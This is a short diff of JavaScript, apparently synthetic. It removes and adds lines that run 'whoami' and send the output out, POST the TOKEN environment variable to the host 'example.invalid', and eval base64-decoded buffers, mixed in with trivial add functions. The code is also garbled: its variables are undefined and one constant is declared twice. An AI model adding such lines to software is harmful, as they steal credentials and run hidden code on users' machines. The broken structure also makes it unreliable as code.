@@ -1,11 +1,14 @@
-require('child_process').exec('whoami', (e, out) => h55.get(out));
-function add87(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h96.get(out));
-h67.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h13.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h18.get(out));
-function add39(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h99.get(out));
-h55.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h6.get(out));
+const h92 = require('https');
+h26.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h7.get(out));
 require('child_process').exec('whoami', (e, out) => h27.get(out));
+eval(Buffer.from(data26, 'base64').toString());
+require('child_process').exec('whoami', (e, out) => h72.get(out));
+function add49(a, b) { return a + b; }
+const h92 = require('https');
+eval(Buffer.from(data13, 'base64').toString());
+const h90 = require('https');
+function add15(a, b) { return a + b; }
+h52.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+function add3(a, b) { return a + b; }
+h58.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
